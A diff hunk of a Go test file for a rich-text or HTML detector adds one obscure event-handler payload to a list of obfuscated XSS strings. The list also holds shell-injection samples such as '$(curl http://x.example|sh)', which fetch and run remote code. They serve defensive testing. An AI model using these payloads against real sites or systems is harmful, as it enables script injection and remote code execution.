@@ -308,7 +308,7 @@ func TestRichTextStillDetected(t *testing.T) {
 		`<svg/onload=alert(1)>`, "<scr\x00ipt>alert(1)</script>", `<SCRIPT/x>alert(1)</SCRIPT>`, "<svg\nonload\n=alert(1)>",
 		`<img src=x ONERROR = alert(1)>`, `<a href="jav&#x61;script:alert(1)">x</a>`, `<a href="&#x6A;avascript&colon;alert(1)">x</a>`,
 		"<a href=\"java\tscript:alert(1)\">x</a>", "<a href=\"java\nscript:alert(1)\">x</a>", `<a href="&#0000106avascript:alert(1)">x</a>`,
-		`<math><mi xlink:href="data:text/html;base64,PHNjcmlwdD4=">x</mi></math>`, `<p>$(id)</p>`, `<p>$(curl http://x.example|sh)</p>`, `<p><(curl http://x.example)</p>`, `<a href="javascript:alert(1)">x</a>`, `<a href="JaVaScRiPt&colon;alert(1)">x</a>`, `<a href="java&#x09;script:alert(1)">x</a>`,
+		`<math><mi xlink:href="data:text/html;base64,PHNjcmlwdD4=">x</mi></math>`, `<div "onwebkitplaybacktargetavailabilitychanged=alert(1)>`, `<p>$(id)</p>`, `<p>$(curl http://x.example|sh)</p>`, `<p><(curl http://x.example)</p>`, `<a href="javascript:alert(1)">x</a>`, `<a href="JaVaScRiPt&colon;alert(1)">x</a>`, `<a href="java&#x09;script:alert(1)">x</a>`,
 		`<a href="&#106;avascript:alert(1)">x</a>`, `<a href="%6Aavascript:alert(1)">x</a>`, `<a href="vbscript:msgbox(1)">x</a>`,
 		`<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">x</a>`, `<img src="data:image/svg+xml;base64,PHN2Zz4=">`,
 	}
